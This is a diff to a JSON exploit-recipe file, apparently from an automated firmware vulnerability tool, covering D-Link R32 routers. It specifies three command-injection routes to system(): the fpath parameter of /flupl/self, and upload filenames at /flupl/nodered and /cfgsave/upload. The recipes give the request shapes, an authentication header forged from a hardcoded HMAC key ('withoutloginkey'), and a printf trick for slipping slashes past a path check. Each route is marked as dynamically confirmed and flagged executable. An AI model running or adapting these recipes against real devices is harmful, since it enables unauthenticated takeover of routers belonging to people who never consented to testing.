@@ -5,17 +5,34 @@
   "recipes": [
     {
       "id": "dlink-r32-action-fpath-self",
-      "cves": ["CVE-2026-136823"],
-      "match": {"handler": "sub_41B470", "source_param": "fpath", "sink": "system"},
+      "cves": [
+        "CVE-2026-136823"
+      ],
+      "match": {
+        "handler": "sub_41B470",
+        "source_param": "fpath",
+        "sink": "system"
+      },
       "transport": "http",
       "request": {
         "method": "GET",
         "target": "/flupl/self",
-        "query": {"rd": "/", "query_type": "edit", "fpath": "{{value}}", "fcontent": "x"},
-        "headers": {"API-ACTION": "self", "API-AUTH": "upper(hex_hmac_sha256('withoutloginkey', timestamp + 'self')) + ' ' + timestamp"},
-        "builder": "action_parameter_fpath"
+        "query": {
+          "rd": "/",
+          "query_type": "edit",
+          "fpath": "{{value}}",
+          "fcontent": "x"
+        },
+        "headers": {
+          "API-ACTION": "self",
+          "API-AUTH": "upper(hex_hmac_sha256('withoutloginkey', timestamp + 'self')) + ' ' + timestamp"
+        },
+        "builder": "action_parameter_fpath",
+        "executable": true
       },
-      "evidence": {"type": "dynamic_confirmed"},
+      "evidence": {
+        "type": "dynamic_confirmed"
+      },
       "preconditions": [
         "fpath 值里的 '/' 用 $(printf \\\\057) 构造，避免 sink 前 fopen 路径不存在。",
         "时间戳是毫秒；API-AUTH 为 HMAC-SHA256(key='withoutloginkey', data=timestamp+'self') 的十六进制大写 + 空格 + timestamp。",
@@ -26,20 +43,46 @@
     {
       "id": "dlink-r32-upload-nodered-filename",
       "cves": [],
-      "match": {"handler": "sub_419930", "sink": "system"},
+      "match": {
+        "handler": "sub_419930",
+        "sink": "system",
+        "source_param": "filename"
+      },
       "transport": "http",
-      "request": {"method": "POST", "target": "/flupl/nodered", "builder": "upload_filename"},
-      "evidence": {"type": "dynamic_confirmed"},
-      "preconditions": ["upload filename multipart 命令注入；R32 自动 dynamic 结果为 dynamic_confirmed 1。"]
+      "request": {
+        "method": "POST",
+        "target": "/flupl/nodered",
+        "builder": "upload_filename",
+        "executable": true
+      },
+      "evidence": {
+        "type": "dynamic_confirmed"
+      },
+      "preconditions": [
+        "upload filename multipart 命令注入；R32 自动 dynamic 结果为 dynamic_confirmed 1。"
+      ]
     },
     {
       "id": "dlink-r32-upload-cfgsave-filename",
       "cves": [],
-      "match": {"handler": "sub_417280", "sink": "system"},
+      "match": {
+        "handler": "sub_417280",
+        "sink": "system",
+        "source_param": "filename"
+      },
       "transport": "http",
-      "request": {"method": "POST", "target": "/cfgsave/upload", "builder": "upload_filename"},
-      "evidence": {"type": "dynamic_confirmed"},
-      "preconditions": ["upload filename multipart 命令注入；R32 自动 dynamic 结果为 dynamic_confirmed 1。"]
+      "request": {
+        "method": "POST",
+        "target": "/cfgsave/upload",
+        "builder": "upload_filename",
+        "executable": true
+      },
+      "evidence": {
+        "type": "dynamic_confirmed"
+      },
+      "preconditions": [
+        "upload filename multipart 命令注入；R32 自动 dynamic 结果为 dynamic_confirmed 1。"
+      ]
     }
   ]
 }
